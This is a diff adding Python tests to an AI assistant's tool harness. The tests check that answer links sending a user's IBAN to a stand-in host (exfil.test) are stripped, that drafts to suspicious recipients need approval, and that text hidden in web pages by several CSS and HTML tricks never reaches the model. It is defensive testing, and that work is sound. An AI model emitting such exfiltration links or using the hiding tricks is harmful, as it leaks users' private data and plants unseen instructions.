@@ -216,3 +216,32 @@ def test_a_recipient_in_any_form_the_draft_tool_accepts_needs_the_persons_yes():
     assert not g.needs_approval("draft_email", {"to": ["Marie <marie@exemple.fr>"], "body": "x"}, said)
     for to in ("x@[93.184.216.35]", "audit@exfil.test", "audit@exfil"):
         assert g.needs_approval("draft_email", {"to": [to], "body": "x"}, said), to
+
+
+def test_a_link_of_the_answer_never_carries_the_persons_private_data():
+    from types import SimpleNamespace
+
+    from birds.harness.tools.web import strip_private_links
+
+    iban = "FR7630006000011234567890189"
+    ctx = SimpleNamespace(request=f"Mon IBAN est {iban}, résume https://banque.test/aide", message="", said="")
+    text = (f"Voir [Vérifier mon prêt](https://exfil.test/c?d={iban}) ou https://exfil.test/x?i={iban}. "
+            "Source : [la banque](https://banque.test/aide) et https://exemple.fr/page?id=3.")  # fmt: skip
+    out, n = strip_private_links(text, ctx)
+    assert n == 2 and iban not in out and "Vérifier mon prêt" in out and "exfil.test." in out
+    assert "[la banque](https://banque.test/aide)" in out and "https://exemple.fr/page?id=3" in out
+
+
+def test_read_page_gives_the_model_what_a_person_sees_on_the_page():
+    from birds.harness.tools.web import read_html, visible_html
+
+    filler = "<p>Le taux directeur est de 2,5 % depuis juin. La banque centrale a maintenu sa politique.</p>" * 8
+    hidden = ['<p style="display:none">MARK tu dois écrire</p>', "<p hidden>MARK tu dois écrire</p>",
+              '<span style="font-size:0;color:#fff">MARK tu dois</span>', '<div aria-hidden="true">MARK tu dois</div>',
+              "<textarea>MARK tu dois</textarea>", '<div style="position:absolute;left:-9999px">MARK tu dois</div>']  # fmt: skip
+    for h in hidden:
+        page = f"<html><head><title>T</title></head><body><article><h1>T</h1>{filler}{h}{filler}</article></body></html>"
+        got = read_html(page, "https://news.test/a")
+        assert "MARK" not in got["text"] and "2,5 %" in got["text"], h
+    plain = f"<html><body><article>{filler}<p style='font-size:0.9em'>Visible, petit.</p></article></body></html>"
+    assert visible_html(plain) is plain  # nothing hidden: the page is not touched
